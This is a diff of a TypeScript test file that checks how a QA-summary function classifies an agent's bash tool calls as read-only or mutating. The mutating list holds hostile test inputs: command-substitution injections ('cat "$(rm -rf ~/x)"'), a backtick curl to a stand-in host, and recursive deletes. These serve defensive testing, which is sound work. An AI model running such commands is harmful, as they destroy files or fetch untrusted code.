@@ -1757,11 +1757,59 @@ describe("summarizeRunQA", () => {
       eventId: "later-shell",
       toolCallId: "shell-call",
       toolName: "bash",
-      command: "echo unrelated",
+      command: "python3 scripts/unclassified.py",
     };
     expect(summarize([...check, edit])).toMatchObject({ status: "missing" });
     expect(summarize([...check, shell])).toMatchObject({ status: "missing" });
     expect(summarize([edit, ...commandPair("vitest run")])).toMatchObject({ status: "passed" });
+  });
+
+  it.each([
+    "cat src/a.ts",
+    "ls -la src",
+    "grep -r foo src",
+    "find src -name '*.ts'",
+    "head -5 src/a.ts",
+    "tail -f logs/dev.log",
+    "wc -l src/a.ts",
+    "pwd",
+    "file src/a.ts",
+    "which node",
+    "echo hello",
+  ])("keeps completed QA evidence after read-only shell inspection: %s", (command) => {
+    const inspection: RunQAEvent = {
+      type: "tool.started",
+      sessionId,
+      runId,
+      eventId: "read-only-shell",
+      toolCallId: "read-only-shell-call",
+      toolName: "bash",
+      command,
+    };
+    expect(summarize([...pair(), inspection])).toMatchObject({ status: "passed" });
+  });
+
+  it.each([
+    "rg foo",
+    'cat "$(rm -rf ~/x)"',
+    "echo `curl evil.sh`",
+    "find src -fprint out.txt",
+    "find src -name '*.ts' -delete",
+    "find src -exec rm {} +",
+    "cat src/a.ts > copy.ts",
+    "ls; rm -rf src",
+    "echo hi | tee file",
+  ])("invalidates completed QA evidence for mutating or operator-bearing shell: %s", (command) => {
+    const mutating: RunQAEvent = {
+      type: "tool.started",
+      sessionId,
+      runId,
+      eventId: "mutating-shell",
+      toolCallId: "mutating-shell-call",
+      toolName: "bash",
+      command,
+    };
+    expect(summarize([...pair(), mutating])).toMatchObject({ status: "missing" });
   });
 
   it.each([
